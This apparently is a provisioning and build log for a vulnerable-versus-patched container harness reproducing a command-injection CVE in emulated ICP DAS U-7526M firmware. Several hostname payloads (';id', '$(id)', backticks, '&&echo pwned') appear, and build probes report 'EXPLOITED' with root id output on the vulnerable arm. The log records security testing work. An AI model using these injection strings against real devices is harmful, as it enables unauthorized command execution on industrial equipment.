@@ -1,0 +1,271 @@
+## 2027-01-02T03:21:15Z provision
+repo_head=01ee0a9a907cdbeb2d29425816bb1131ae67afd2
+branch=cve/CVE-2026-128803
+store_sha256=52811873d12bf174f103b7770f956895af3061d52dfc18d787f4a970adcb7e37
+Containerfile_sha256=f416fe7c8f5cea8654721722329b9b067080f5d37afb43c1f16a3f4fd58864b0
+arms_tsv_sha256=7c1cfea11940c8846a50e7030be1d98cd92de7e5ffc4cb52d724e3d36eff6fec
+vuln ff-icpdas-128803-vuln localhost/ff-icpdas-128803-vuln:16.0.0.0-vuln 10.20.0.226:8207 arm_sha256=d70610d04079b4506b13aa6fc1be1e5edd643440a565e95d2c51dfac6841b79f
+patched ff-icpdas-128803-patched localhost/ff-icpdas-128803-patched:16.0.3.0-patched 10.20.0.226:8208 arm_sha256=b826e5c04304c4984c4237da6452101e5a059f3541a47ca9659f263b4c2f8e19
+## operator@10.20.0.226 sudo -n podman build --build-arg BASE_IMAGE=docker.io/library/alpine:3.20 --build-arg ARM=vuln --build-arg EXPECTED_VERSION=16.0.0.0 --build-arg VICTIM=ff-icpdas-128803-vuln -t localhost/ff-icpdas-128803-vuln:16.0.0.0-vuln /tmp/ff-icpdas-128803-stage
+## exit 0
+STEP 1/14: FROM docker.io/library/alpine:3.20
+STEP 2/14: ARG ARM
+--> Using cache f829b672544929d704e44d147d8074674d7110ce2111e4bcc54b9eb8a644cf46
+--> f829b672544
+STEP 3/14: ARG EXPECTED_VERSION
+--> Using cache 2467a4e7d67ba0d3512adfaf8111c56a3f5f678f44eb928ed195036b2b09ecef
+--> 2467a4e7d67
+STEP 4/14: ARG VICTIM
+--> Using cache 2390b4e2040aba8a857511c7d507a7515d50168f5a49b657bdcaea1bf0f1952f
+--> 2390b4e2040
+STEP 5/14: LABEL org.opencontainers.image.title="${VICTIM}"       org.opencontainers.image.description="ICP DAS U-7526M ${ARM} arm for CVE-2026-128803"       ff.victim="${VICTIM}"       ff.product="u-7526m_firmware"       ff.cve="CVE-2026-128803"       ff.arm="${ARM}"       ff.version="${EXPECTED_VERSION}"       ff.emulated="true"
+--> b45ace65f5b
+STEP 6/14: RUN apk add --no-cache python3
+fetch https://dl-cdn.alpinelinux.org/alpine/v3.20/main/x86_64/APKINDEX.tar.gz
+fetch https://dl-cdn.alpinelinux.org/alpine/v3.20/community/x86_64/APKINDEX.tar.gz
+(1/17) Installing libbz2 (1.0.8-r6)
+(2/17) Installing libexpat (2.8.1-r0)
+(3/17) Installing libffi (3.4.6-r0)
+(4/17) Installing gdbm (1.23-r1)
+(5/17) Installing xz-libs (5.8.3-r0)
+(6/17) Installing libgcc (13.2.1_git20240309-r1)
+(7/17) Installing libstdc++ (13.2.1_git20240309-r1)
+(8/17) Installing mpdecimal (4.0.0-r0)
+(9/17) Installing ncurses-terminfo-base (6.4_p20240420-r2)
+(10/17) Installing libncursesw (6.4_p20240420-r2)
+(11/17) Installing libpanelw (6.4_p20240420-r2)
+(12/17) Installing readline (8.2.10-r0)
+(13/17) Installing sqlite-libs (3.45.3-r3)
+(14/17) Installing python3 (3.12.13-r0)
+(15/17) Installing python3-pycache-pyc0 (3.12.13-r0)
+(16/17) Installing pyc (3.12.13-r0)
+(17/17) Installing python3-pyc (3.12.13-r0)
+Executing busybox-1.36.1-r31.trigger
+OK: 50 MiB in 31 packages
+--> 6e9ff7e2298
+STEP 7/14: COPY app /opt/app
+--> c5045255fa4
+STEP 8/14: WORKDIR /opt/app
+--> 91d9b2ce5c0
+STEP 9/14: RUN install -m 755 /opt/app/WebAllCommand.sh /usr/local/bin/WebAllCommand.sh
+--> ce77f41950f
+STEP 10/14: RUN set -eu;     version=$(python3 -c "import sys; sys.path.insert(0, '/opt/app'); import sethostnameapi;               print(sethostnameapi.ARM_FLAGS['${ARM}']['version'])");     [ "$version" = "${EXPECTED_VERSION}" ] || {       echo "app code reports $version, arms.tsv says ${EXPECTED_VERSION}" >&2; exit 1; };     app_sha=$(python3 -c "import sys; sys.path.insert(0, '/opt/app'); import sethostnameapi;               print(sethostnameapi.app_sha256())");     file_sha=$(sha256sum /opt/app/sethostnameapi.py | cut -d' ' -f1);     [ "$app_sha" = "$file_sha" ] || {       echo "arm file cites app_sha256 $app_sha, the shipped sethostnameapi.py is $file_sha" >&2; exit 1; };     [ -x /usr/local/bin/WebAllCommand.sh ] || {       echo "app/WebAllCommand.sh did not land as an executable /usr/local/bin/WebAllCommand.sh" >&2;       exit 1; };     {       echo "arm ${ARM} version ${version} (arms.tsv EXPECTED_VERSION verified)";       echo "app_sha256 ${app_sha} (matches the shipped /opt/app/sethostnameapi.py)";     } > /opt/app/build-version.txt;     python3 /opt/app/sethostnameapi.py --arm "${ARM}" --self-test > /opt/app/build-selftest.txt 2>&1;     python3 /opt/app/sethostnameapi.py --arm "${ARM}" --execute > /opt/app/build-execute.txt 2>&1;     cp /opt/app/build-execute.txt /opt/app/build-probe.txt;     measured=$( /usr/bin/id );     declared=$(python3 -c "import sys; sys.path.insert(0,'/opt/app'); import sethostnameapi;                import sys as s; s.stdout.write(sethostnameapi.DECLARED_STDOUT['id'].strip())");     [ "$measured" = "$declared" ] || {       echo "this image prints '$measured', app/sethostnameapi.py publishes '$declared'" >&2; exit 1; };     stub=$( /usr/local/bin/WebAllCommand.sh set_hostname u7526m );     [ "$stub" = "WebAllCommand.sh: set_hostname u7526m" ] || {       echo "the installed stub printed '$stub', the model says 'WebAllCommand.sh: set_hostname u7526m'" >&2;       exit 1; };     echo "id output $measured (the output the vuln arm's injection returns is this image's own)"       >> /opt/app/build-probe.txt;     echo "stub output $stub (the installed /usr/local/bin/WebAllCommand.sh matches the model)"       >> /opt/app/build-probe.txt;     response=$(python3 /opt/app/sethostnameapi.py --arm "${ARM}" --dump-response                  'GET /SetHostname?hostname=u7526m%3Bid');     if [ "${ARM}" = vuln ]; then       echo "$response" | grep -qF "$measured" || {         echo "the vuln arm's answer does not contain this image's measured id output" >&2; exit 1; };       echo "$response" | grep -qF 'WebAllCommand.sh: set_hostname u7526m' || {         echo "the vuln arm's answer does not contain the tool's own output" >&2; exit 1; };       echo "exploit-vuln: EXPLOITED (the answer to the graded request carried this image's id)"         >> /opt/app/build-probe.txt;     else       echo "$response" | grep -qF 'WebAllCommand.sh: set_hostname u7526m;id' || {         echo "the patched arm did not return the injected value as data" >&2; exit 1; };       echo "$response" | grep -qF "$measured" && {         echo "the patched arm still executed the injected id" >&2; exit 1; };       echo "exploit-patched: NOT-VULNERABLE (the value is quoted; no uid= line in the answer)"         >> /opt/app/build-probe.txt;     fi
+--> bf7abb05843
+STEP 11/14: EXPOSE 8080
+--> 19ac4e366c1
+STEP 12/14: ENV ICPDAS_ARM=${ARM}
+--> 2a64e9565ea
+STEP 13/14: ENV ICPDAS_BIND=0.0.0.0
+--> cb56ba5d23d
+STEP 14/14: CMD ["sh", "-c", "exec python3 /opt/app/sethostnameapi.py --arm \"$ICPDAS_ARM\"                 --bind \"$ICPDAS_BIND\" --serve 8080"]
+COMMIT localhost/ff-icpdas-128803-vuln:16.0.0.0-vuln
+--> 1323588eb88
+Successfully tagged localhost/ff-icpdas-128803-vuln:16.0.0.0-vuln
+1323588eb88496e955373c45ad937b19860647f38523c0984a9abb6e0bc6d575
+## operator@10.20.0.226 sudo -n podman build --build-arg BASE_IMAGE=docker.io/library/alpine:3.20 --build-arg ARM=patched --build-arg EXPECTED_VERSION=16.0.3.0 --build-arg VICTIM=ff-icpdas-128803-patched -t localhost/ff-icpdas-128803-patched:16.0.3.0-patched /tmp/ff-icpdas-128803-stage
+## exit 0
+STEP 1/14: FROM docker.io/library/alpine:3.20
+STEP 2/14: ARG ARM
+--> Using cache f829b672544929d704e44d147d8074674d7110ce2111e4bcc54b9eb8a644cf46
+--> f829b672544
+STEP 3/14: ARG EXPECTED_VERSION
+--> Using cache 2467a4e7d67ba0d3512adfaf8111c56a3f5f678f44eb928ed195036b2b09ecef
+--> 2467a4e7d67
+STEP 4/14: ARG VICTIM
+--> Using cache 2390b4e2040aba8a857511c7d507a7515d50168f5a49b657bdcaea1bf0f1952f
+--> 2390b4e2040
+STEP 5/14: LABEL org.opencontainers.image.title="${VICTIM}"       org.opencontainers.image.description="ICP DAS U-7526M ${ARM} arm for CVE-2026-128803"       ff.victim="${VICTIM}"       ff.product="u-7526m_firmware"       ff.cve="CVE-2026-128803"       ff.arm="${ARM}"       ff.version="${EXPECTED_VERSION}"       ff.emulated="true"
+--> Using cache b45ace65f5b87a77e7876bf452b8c3a7c7341e7ef1f04f0dbfd17f06e42d1e83
+--> b45ace65f5b
+STEP 6/14: RUN apk add --no-cache python3
+fetch https://dl-cdn.alpinelinux.org/alpine/v3.20/main/x86_64/APKINDEX.tar.gz
+fetch https://dl-cdn.alpinelinux.org/alpine/v3.20/community/x86_64/APKINDEX.tar.gz
+(1/17) Installing libbz2 (1.0.8-r6)
+(2/17) Installing libexpat (2.8.1-r0)
+(3/17) Installing libffi (3.4.6-r0)
+(4/17) Installing gdbm (1.23-r1)
+(5/17) Installing xz-libs (5.8.3-r0)
+(6/17) Installing libgcc (13.2.1_git20240309-r1)
+(7/17) Installing libstdc++ (13.2.1_git20240309-r1)
+(8/17) Installing mpdecimal (4.0.0-r0)
+(9/17) Installing ncurses-terminfo-base (6.4_p20240420-r2)
+(10/17) Installing libncursesw (6.4_p20240420-r2)
+(11/17) Installing libpanelw (6.4_p20240420-r2)
+(12/17) Installing readline (8.2.10-r0)
+(13/17) Installing sqlite-libs (3.45.3-r3)
+(14/17) Installing python3 (3.12.13-r0)
+(15/17) Installing python3-pycache-pyc0 (3.12.13-r0)
+(16/17) Installing pyc (3.12.13-r0)
+(17/17) Installing python3-pyc (3.12.13-r0)
+Executing busybox-1.36.1-r31.trigger
+OK: 50 MiB in 31 packages
+--> 5a701d6f424
+STEP 7/14: COPY app /opt/app
+--> d4b4e935afb
+STEP 8/14: WORKDIR /opt/app
+--> ed1fbb7ad65
+STEP 9/14: RUN install -m 755 /opt/app/WebAllCommand.sh /usr/local/bin/WebAllCommand.sh
+--> 164bc390e6a
+STEP 10/14: RUN set -eu;     version=$(python3 -c "import sys; sys.path.insert(0, '/opt/app'); import sethostnameapi;               print(sethostnameapi.ARM_FLAGS['${ARM}']['version'])");     [ "$version" = "${EXPECTED_VERSION}" ] || {       echo "app code reports $version, arms.tsv says ${EXPECTED_VERSION}" >&2; exit 1; };     app_sha=$(python3 -c "import sys; sys.path.insert(0, '/opt/app'); import sethostnameapi;               print(sethostnameapi.app_sha256())");     file_sha=$(sha256sum /opt/app/sethostnameapi.py | cut -d' ' -f1);     [ "$app_sha" = "$file_sha" ] || {       echo "arm file cites app_sha256 $app_sha, the shipped sethostnameapi.py is $file_sha" >&2; exit 1; };     [ -x /usr/local/bin/WebAllCommand.sh ] || {       echo "app/WebAllCommand.sh did not land as an executable /usr/local/bin/WebAllCommand.sh" >&2;       exit 1; };     {       echo "arm ${ARM} version ${version} (arms.tsv EXPECTED_VERSION verified)";       echo "app_sha256 ${app_sha} (matches the shipped /opt/app/sethostnameapi.py)";     } > /opt/app/build-version.txt;     python3 /opt/app/sethostnameapi.py --arm "${ARM}" --self-test > /opt/app/build-selftest.txt 2>&1;     python3 /opt/app/sethostnameapi.py --arm "${ARM}" --execute > /opt/app/build-execute.txt 2>&1;     cp /opt/app/build-execute.txt /opt/app/build-probe.txt;     measured=$( /usr/bin/id );     declared=$(python3 -c "import sys; sys.path.insert(0,'/opt/app'); import sethostnameapi;                import sys as s; s.stdout.write(sethostnameapi.DECLARED_STDOUT['id'].strip())");     [ "$measured" = "$declared" ] || {       echo "this image prints '$measured', app/sethostnameapi.py publishes '$declared'" >&2; exit 1; };     stub=$( /usr/local/bin/WebAllCommand.sh set_hostname u7526m );     [ "$stub" = "WebAllCommand.sh: set_hostname u7526m" ] || {       echo "the installed stub printed '$stub', the model says 'WebAllCommand.sh: set_hostname u7526m'" >&2;       exit 1; };     echo "id output $measured (the output the vuln arm's injection returns is this image's own)"       >> /opt/app/build-probe.txt;     echo "stub output $stub (the installed /usr/local/bin/WebAllCommand.sh matches the model)"       >> /opt/app/build-probe.txt;     response=$(python3 /opt/app/sethostnameapi.py --arm "${ARM}" --dump-response                  'GET /SetHostname?hostname=u7526m%3Bid');     if [ "${ARM}" = vuln ]; then       echo "$response" | grep -qF "$measured" || {         echo "the vuln arm's answer does not contain this image's measured id output" >&2; exit 1; };       echo "$response" | grep -qF 'WebAllCommand.sh: set_hostname u7526m' || {         echo "the vuln arm's answer does not contain the tool's own output" >&2; exit 1; };       echo "exploit-vuln: EXPLOITED (the answer to the graded request carried this image's id)"         >> /opt/app/build-probe.txt;     else       echo "$response" | grep -qF 'WebAllCommand.sh: set_hostname u7526m;id' || {         echo "the patched arm did not return the injected value as data" >&2; exit 1; };       echo "$response" | grep -qF "$measured" && {         echo "the patched arm still executed the injected id" >&2; exit 1; };       echo "exploit-patched: NOT-VULNERABLE (the value is quoted; no uid= line in the answer)"         >> /opt/app/build-probe.txt;     fi
+--> 31cc30a0ae0
+STEP 11/14: EXPOSE 8080
+--> 8336f5b9843
+STEP 12/14: ENV ICPDAS_ARM=${ARM}
+--> ed82342371d
+STEP 13/14: ENV ICPDAS_BIND=0.0.0.0
+--> af698274ade
+STEP 14/14: CMD ["sh", "-c", "exec python3 /opt/app/sethostnameapi.py --arm \"$ICPDAS_ARM\"                 --bind \"$ICPDAS_BIND\" --serve 8080"]
+COMMIT localhost/ff-icpdas-128803-patched:16.0.3.0-patched
+--> 05a944ee17e
+Successfully tagged localhost/ff-icpdas-128803-patched:16.0.3.0-patched
+05a944ee17e6be8ab0dbf80171031b8af7a65865f5041f1d63a6cc2ba24f86d3
+## 2027-01-02T03:21:24Z container state
+vuln  ff-icpdas-128803-vuln  running 1323588eb88496e955373c45ad937b19860647f38523c0984a9abb6e0bc6d575 969ae83f115255c1e144137502190acf0f4bff3617feb5af151a9d3caa7e3a87
+patched  ff-icpdas-128803-patched  running 05a944ee17e6be8ab0dbf80171031b8af7a65865f5041f1d63a6cc2ba24f86d3 d4ec1866e207e799429dc0417ece8e7d1852c08ff096cd292961970a7fe5640d
+## 2027-01-02T03:21:25Z the image's own build transcript
+--- vuln
+SKIP GET /SetHostname?hostname=u7526m%3Bid: WebAllCommand.sh set_hostname u7526m;id (output depends on the base image, checked in the image)
+SKIP GET /SetHostname?hostname=u7526m;id: WebAllCommand.sh set_hostname u7526m;id (output depends on the base image, checked in the image)
+SKIP GET /SetHostname?hostname=%24%28id%29: WebAllCommand.sh set_hostname $(id) (output depends on the base image, checked in the image)
+SKIP GET /SetHostname?hostname=$(id): WebAllCommand.sh set_hostname $(id) (output depends on the base image, checked in the image)
+SKIP GET /SetHostname?hostname=u7526m%60id%60: WebAllCommand.sh set_hostname u7526m`id` (output depends on the base image, checked in the image)
+SKIP GET /sethostname?hostname=u7526m;id: WebAllCommand.sh set_hostname u7526m;id (output depends on the base image, checked in the image)
+SKIP POST /SetHostname: WebAllCommand.sh set_hostname u7526m;id (output depends on the base image, checked in the image)
+SKIP POST /SetHostname: WebAllCommand.sh set_hostname $(id) (output depends on the base image, checked in the image)
+RAN  WebAllCommand.sh set_hostname u7526m (exit 0)
+RAN  WebAllCommand.sh set_hostname u7526m&&echo pwned (exit 0)
+RAN  WebAllCommand.sh set_hostname u7526m (exit 0)
+id output uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video) (the output the vuln arm's injection returns is this image's own)
+stub output WebAllCommand.sh: set_hostname u7526m (the installed /usr/local/bin/WebAllCommand.sh matches the model)
+exploit-vuln: EXPLOITED (the answer to the graded request carried this image's id)
+--- patched
+SKIP GET /SetHostname?hostname=u7526m%3Bid: WebAllCommand.sh set_hostname 'u7526m;id' (output depends on the base image, checked in the image)
+SKIP GET /SetHostname?hostname=u7526m;id: WebAllCommand.sh set_hostname 'u7526m;id' (output depends on the base image, checked in the image)
+SKIP GET /SetHostname?hostname=%24%28id%29: WebAllCommand.sh set_hostname '$(id)' (output depends on the base image, checked in the image)
+SKIP GET /SetHostname?hostname=$(id): WebAllCommand.sh set_hostname '$(id)' (output depends on the base image, checked in the image)
+SKIP GET /SetHostname?hostname=u7526m%60id%60: WebAllCommand.sh set_hostname 'u7526m`id`' (output depends on the base image, checked in the image)
+SKIP GET /sethostname?hostname=u7526m;id: WebAllCommand.sh set_hostname 'u7526m;id' (output depends on the base image, checked in the image)
+SKIP POST /SetHostname: WebAllCommand.sh set_hostname 'u7526m;id' (output depends on the base image, checked in the image)
+SKIP POST /SetHostname: WebAllCommand.sh set_hostname '$(id)' (output depends on the base image, checked in the image)
+RAN  WebAllCommand.sh set_hostname 'u7526m' (exit 0)
+RAN  WebAllCommand.sh set_hostname 'u7526m&&echo pwned' (exit 0)
+RAN  WebAllCommand.sh set_hostname 'u7526m' (exit 0)
+id output uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video) (the output the vuln arm's injection returns is this image's own)
+stub output WebAllCommand.sh: set_hostname u7526m (the installed /usr/local/bin/WebAllCommand.sh matches the model)
+exploit-patched: NOT-VULNERABLE (the value is quoted; no uid= line in the answer)
+## 2027-01-02T03:24:46Z provision
+repo_head=01ee0a9a907cdbeb2d29425816bb1131ae67afd2
+branch=cve/CVE-2026-128803
+store_sha256=9ee8200ec25f5498a0d2862c2e41d891d09b86d2216e4d670d5d846584367053
+Containerfile_sha256=f416fe7c8f5cea8654721722329b9b067080f5d37afb43c1f16a3f4fd58864b0
+arms_tsv_sha256=7c1cfea11940c8846a50e7030be1d98cd92de7e5ffc4cb52d724e3d36eff6fec
+vuln ff-icpdas-128803-vuln localhost/ff-icpdas-128803-vuln:16.0.0.0-vuln 10.20.0.226:8207 arm_sha256=604e1a578ad673188addc0c4c8bc8811781ca928ae629716fba55579ac3ada08
+patched ff-icpdas-128803-patched localhost/ff-icpdas-128803-patched:16.0.3.0-patched 10.20.0.226:8208 arm_sha256=b1c05b7f362c751e2886312fd9af8d4e03d2a58d9cf7066fed6328c640a22a5f
+## operator@10.20.0.226 sudo -n podman build --build-arg BASE_IMAGE=docker.io/library/alpine:3.20 --build-arg ARM=vuln --build-arg EXPECTED_VERSION=16.0.0.0 --build-arg VICTIM=ff-icpdas-128803-vuln -t localhost/ff-icpdas-128803-vuln:16.0.0.0-vuln /tmp/ff-icpdas-128803-stage
+## exit 0
+STEP 1/14: FROM docker.io/library/alpine:3.20
+STEP 2/14: ARG ARM
+--> Using cache f829b672544929d704e44d147d8074674d7110ce2111e4bcc54b9eb8a644cf46
+--> f829b672544
+STEP 3/14: ARG EXPECTED_VERSION
+--> Using cache 2467a4e7d67ba0d3512adfaf8111c56a3f5f678f44eb928ed195036b2b09ecef
+--> 2467a4e7d67
+STEP 4/14: ARG VICTIM
+--> Using cache 2390b4e2040aba8a857511c7d507a7515d50168f5a49b657bdcaea1bf0f1952f
+--> 2390b4e2040
+STEP 5/14: LABEL org.opencontainers.image.title="${VICTIM}"       org.opencontainers.image.description="ICP DAS U-7526M ${ARM} arm for CVE-2026-128803"       ff.victim="${VICTIM}"       ff.product="u-7526m_firmware"       ff.cve="CVE-2026-128803"       ff.arm="${ARM}"       ff.version="${EXPECTED_VERSION}"       ff.emulated="true"
+--> Using cache b45ace65f5b87a77e7876bf452b8c3a7c7341e7ef1f04f0dbfd17f06e42d1e83
+--> b45ace65f5b
+STEP 6/14: RUN apk add --no-cache python3
+--> Using cache 6e9ff7e2298e2a7be9d3cf04dc54648627dc81fdc8f0a318c2fc8b2f34831504
+--> 6e9ff7e2298
+STEP 7/14: COPY app /opt/app
+--> cd3beb9816f
+STEP 8/14: WORKDIR /opt/app
+--> ff499a74d4d
+STEP 9/14: RUN install -m 755 /opt/app/WebAllCommand.sh /usr/local/bin/WebAllCommand.sh
+--> e9fe1c58b75
+STEP 10/14: RUN set -eu;     version=$(python3 -c "import sys; sys.path.insert(0, '/opt/app'); import sethostnameapi;               print(sethostnameapi.ARM_FLAGS['${ARM}']['version'])");     [ "$version" = "${EXPECTED_VERSION}" ] || {       echo "app code reports $version, arms.tsv says ${EXPECTED_VERSION}" >&2; exit 1; };     app_sha=$(python3 -c "import sys; sys.path.insert(0, '/opt/app'); import sethostnameapi;               print(sethostnameapi.app_sha256())");     file_sha=$(sha256sum /opt/app/sethostnameapi.py | cut -d' ' -f1);     [ "$app_sha" = "$file_sha" ] || {       echo "arm file cites app_sha256 $app_sha, the shipped sethostnameapi.py is $file_sha" >&2; exit 1; };     [ -x /usr/local/bin/WebAllCommand.sh ] || {       echo "app/WebAllCommand.sh did not land as an executable /usr/local/bin/WebAllCommand.sh" >&2;       exit 1; };     {       echo "arm ${ARM} version ${version} (arms.tsv EXPECTED_VERSION verified)";       echo "app_sha256 ${app_sha} (matches the shipped /opt/app/sethostnameapi.py)";     } > /opt/app/build-version.txt;     python3 /opt/app/sethostnameapi.py --arm "${ARM}" --self-test > /opt/app/build-selftest.txt 2>&1;     python3 /opt/app/sethostnameapi.py --arm "${ARM}" --execute > /opt/app/build-execute.txt 2>&1;     cp /opt/app/build-execute.txt /opt/app/build-probe.txt;     measured=$( /usr/bin/id );     declared=$(python3 -c "import sys; sys.path.insert(0,'/opt/app'); import sethostnameapi;                import sys as s; s.stdout.write(sethostnameapi.DECLARED_STDOUT['id'].strip())");     [ "$measured" = "$declared" ] || {       echo "this image prints '$measured', app/sethostnameapi.py publishes '$declared'" >&2; exit 1; };     stub=$( /usr/local/bin/WebAllCommand.sh set_hostname u7526m );     [ "$stub" = "WebAllCommand.sh: set_hostname u7526m" ] || {       echo "the installed stub printed '$stub', the model says 'WebAllCommand.sh: set_hostname u7526m'" >&2;       exit 1; };     echo "id output $measured (the output the vuln arm's injection returns is this image's own)"       >> /opt/app/build-probe.txt;     echo "stub output $stub (the installed /usr/local/bin/WebAllCommand.sh matches the model)"       >> /opt/app/build-probe.txt;     response=$(python3 /opt/app/sethostnameapi.py --arm "${ARM}" --dump-response                  'GET /SetHostname?hostname=u7526m%3Bid');     if [ "${ARM}" = vuln ]; then       echo "$response" | grep -qF "$measured" || {         echo "the vuln arm's answer does not contain this image's measured id output" >&2; exit 1; };       echo "$response" | grep -qF 'WebAllCommand.sh: set_hostname u7526m' || {         echo "the vuln arm's answer does not contain the tool's own output" >&2; exit 1; };       echo "exploit-vuln: EXPLOITED (the answer to the graded request carried this image's id)"         >> /opt/app/build-probe.txt;     else       echo "$response" | grep -qF 'WebAllCommand.sh: set_hostname u7526m;id' || {         echo "the patched arm did not return the injected value as data" >&2; exit 1; };       echo "$response" | grep -qF "$measured" && {         echo "the patched arm still executed the injected id" >&2; exit 1; };       echo "exploit-patched: NOT-VULNERABLE (the value is quoted; no uid= line in the answer)"         >> /opt/app/build-probe.txt;     fi
+--> 616463a2843
+STEP 11/14: EXPOSE 8080
+--> 61dd1ac5bc4
+STEP 12/14: ENV ICPDAS_ARM=${ARM}
+--> 7eebe2d9b84
+STEP 13/14: ENV ICPDAS_BIND=0.0.0.0
+--> 31ab64e65dc
+STEP 14/14: CMD ["sh", "-c", "exec python3 /opt/app/sethostnameapi.py --arm \"$ICPDAS_ARM\"                 --bind \"$ICPDAS_BIND\" --serve 8080"]
+COMMIT localhost/ff-icpdas-128803-vuln:16.0.0.0-vuln
+--> b0e03c3e268
+Successfully tagged localhost/ff-icpdas-128803-vuln:16.0.0.0-vuln
+b0e03c3e2689ce3f6932ff87aa6d3102e8a80b96c5ab1eca11f9e9735c49aaf8
+## operator@10.20.0.226 sudo -n podman build --build-arg BASE_IMAGE=docker.io/library/alpine:3.20 --build-arg ARM=patched --build-arg EXPECTED_VERSION=16.0.3.0 --build-arg VICTIM=ff-icpdas-128803-patched -t localhost/ff-icpdas-128803-patched:16.0.3.0-patched /tmp/ff-icpdas-128803-stage
+## exit 0
+STEP 1/14: FROM docker.io/library/alpine:3.20
+STEP 2/14: ARG ARM
+--> Using cache f829b672544929d704e44d147d8074674d7110ce2111e4bcc54b9eb8a644cf46
+--> f829b672544
+STEP 3/14: ARG EXPECTED_VERSION
+--> Using cache 2467a4e7d67ba0d3512adfaf8111c56a3f5f678f44eb928ed195036b2b09ecef
+--> 2467a4e7d67
+STEP 4/14: ARG VICTIM
+--> Using cache 2390b4e2040aba8a857511c7d507a7515d50168f5a49b657bdcaea1bf0f1952f
+--> 2390b4e2040
+STEP 5/14: LABEL org.opencontainers.image.title="${VICTIM}"       org.opencontainers.image.description="ICP DAS U-7526M ${ARM} arm for CVE-2026-128803"       ff.victim="${VICTIM}"       ff.product="u-7526m_firmware"       ff.cve="CVE-2026-128803"       ff.arm="${ARM}"       ff.version="${EXPECTED_VERSION}"       ff.emulated="true"
+--> Using cache b45ace65f5b87a77e7876bf452b8c3a7c7341e7ef1f04f0dbfd17f06e42d1e83
+--> b45ace65f5b
+STEP 6/14: RUN apk add --no-cache python3
+--> Using cache 5a701d6f4248866a72b9e9c0dc5563cdc5a90e7f9d58f4276416638a5ec0c79c
+--> 5a701d6f424
+STEP 7/14: COPY app /opt/app
+--> c746dc9f9b5
+STEP 8/14: WORKDIR /opt/app
+--> a05da840ade
+STEP 9/14: RUN install -m 755 /opt/app/WebAllCommand.sh /usr/local/bin/WebAllCommand.sh
+--> 1ed558b4dd2
+STEP 10/14: RUN set -eu;     version=$(python3 -c "import sys; sys.path.insert(0, '/opt/app'); import sethostnameapi;               print(sethostnameapi.ARM_FLAGS['${ARM}']['version'])");     [ "$version" = "${EXPECTED_VERSION}" ] || {       echo "app code reports $version, arms.tsv says ${EXPECTED_VERSION}" >&2; exit 1; };     app_sha=$(python3 -c "import sys; sys.path.insert(0, '/opt/app'); import sethostnameapi;               print(sethostnameapi.app_sha256())");     file_sha=$(sha256sum /opt/app/sethostnameapi.py | cut -d' ' -f1);     [ "$app_sha" = "$file_sha" ] || {       echo "arm file cites app_sha256 $app_sha, the shipped sethostnameapi.py is $file_sha" >&2; exit 1; };     [ -x /usr/local/bin/WebAllCommand.sh ] || {       echo "app/WebAllCommand.sh did not land as an executable /usr/local/bin/WebAllCommand.sh" >&2;       exit 1; };     {       echo "arm ${ARM} version ${version} (arms.tsv EXPECTED_VERSION verified)";       echo "app_sha256 ${app_sha} (matches the shipped /opt/app/sethostnameapi.py)";     } > /opt/app/build-version.txt;     python3 /opt/app/sethostnameapi.py --arm "${ARM}" --self-test > /opt/app/build-selftest.txt 2>&1;     python3 /opt/app/sethostnameapi.py --arm "${ARM}" --execute > /opt/app/build-execute.txt 2>&1;     cp /opt/app/build-execute.txt /opt/app/build-probe.txt;     measured=$( /usr/bin/id );     declared=$(python3 -c "import sys; sys.path.insert(0,'/opt/app'); import sethostnameapi;                import sys as s; s.stdout.write(sethostnameapi.DECLARED_STDOUT['id'].strip())");     [ "$measured" = "$declared" ] || {       echo "this image prints '$measured', app/sethostnameapi.py publishes '$declared'" >&2; exit 1; };     stub=$( /usr/local/bin/WebAllCommand.sh set_hostname u7526m );     [ "$stub" = "WebAllCommand.sh: set_hostname u7526m" ] || {       echo "the installed stub printed '$stub', the model says 'WebAllCommand.sh: set_hostname u7526m'" >&2;       exit 1; };     echo "id output $measured (the output the vuln arm's injection returns is this image's own)"       >> /opt/app/build-probe.txt;     echo "stub output $stub (the installed /usr/local/bin/WebAllCommand.sh matches the model)"       >> /opt/app/build-probe.txt;     response=$(python3 /opt/app/sethostnameapi.py --arm "${ARM}" --dump-response                  'GET /SetHostname?hostname=u7526m%3Bid');     if [ "${ARM}" = vuln ]; then       echo "$response" | grep -qF "$measured" || {         echo "the vuln arm's answer does not contain this image's measured id output" >&2; exit 1; };       echo "$response" | grep -qF 'WebAllCommand.sh: set_hostname u7526m' || {         echo "the vuln arm's answer does not contain the tool's own output" >&2; exit 1; };       echo "exploit-vuln: EXPLOITED (the answer to the graded request carried this image's id)"         >> /opt/app/build-probe.txt;     else       echo "$response" | grep -qF 'WebAllCommand.sh: set_hostname u7526m;id' || {         echo "the patched arm did not return the injected value as data" >&2; exit 1; };       echo "$response" | grep -qF "$measured" && {         echo "the patched arm still executed the injected id" >&2; exit 1; };       echo "exploit-patched: NOT-VULNERABLE (the value is quoted; no uid= line in the answer)"         >> /opt/app/build-probe.txt;     fi
+--> 941f5254f41
+STEP 11/14: EXPOSE 8080
+--> 4daf576a0a8
+STEP 12/14: ENV ICPDAS_ARM=${ARM}
+--> a34086abeab
+STEP 13/14: ENV ICPDAS_BIND=0.0.0.0
+--> 5ec1a275578
+STEP 14/14: CMD ["sh", "-c", "exec python3 /opt/app/sethostnameapi.py --arm \"$ICPDAS_ARM\"                 --bind \"$ICPDAS_BIND\" --serve 8080"]
+COMMIT localhost/ff-icpdas-128803-patched:16.0.3.0-patched
+--> 5b7b00c09f5
+Successfully tagged localhost/ff-icpdas-128803-patched:16.0.3.0-patched
+5b7b00c09f5c513dd7c4b1b5d35285d30d67a6676fc8d2cdc374f37fcf8f853c
+## 2027-01-02T03:25:13Z container state
+vuln  ff-icpdas-128803-vuln  running b0e03c3e2689ce3f6932ff87aa6d3102e8a80b96c5ab1eca11f9e9735c49aaf8 02cbdcf3b1800b0aa69a8e045b42aa19fe604bfc0116b37f5bd82abb969d4d45
+patched  ff-icpdas-128803-patched  running 5b7b00c09f5c513dd7c4b1b5d35285d30d67a6676fc8d2cdc374f37fcf8f853c 3a9e5c35e78b196e2803db381de573cbf824a474bdbb34b383633e157b268ac8
+## 2027-01-02T03:25:14Z the image's own build transcript
+--- vuln
+SKIP GET /SetHostname?hostname=u7526m%3Bid: WebAllCommand.sh set_hostname u7526m;id (output depends on the base image, checked in the image)
